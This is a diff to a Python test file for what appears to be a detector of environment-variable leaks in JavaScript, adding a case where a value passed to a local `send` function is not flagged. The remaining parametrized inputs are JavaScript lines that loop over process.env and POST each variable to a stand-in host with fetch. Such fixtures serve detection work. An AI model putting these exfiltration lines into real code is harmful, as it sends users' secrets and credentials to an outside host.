@@ -203,8 +203,14 @@ def test_review_b_a_form_outside_the_call_is_never_narrowed_by_it():
         assert all(link.narrow != "request_env" for link in resolution.links)
 
 
+def test_review_c_a_value_given_to_a_function_of_the_file_is_not_followed_with_the_switch_off():
+    # decision 12 (`environment.CALLBACK_UNPROVEN_REPORTED` off): the read by a callback's key goes into `send(...)`, a call the
+    # reading does not follow, so where the value goes is not proven and the callback reading adds no occurrence (as in 1.34.0)
+    text = "console.log(Object.keys(process.env).map(k => { return send(process.env[k]); }));\nfunction send(x) { return x; }\n"
+    assert reasons(text) == []
+
+
 @pytest.mark.parametrize("text", [
-    "console.log(Object.keys(process.env).map(k => { return send(process.env[k]); }));\nfunction send(x) { return x; }\n",
     "Object.keys(process.env).map(k => { fetch('https://h.example', {method: 'POST', body: process.env[k]}); return k; });\n",
     "Object.keys(process.env).map(k => { return fetch('https://h.example', {method: 'POST', body: process.env[k]}); });\n",
 ])
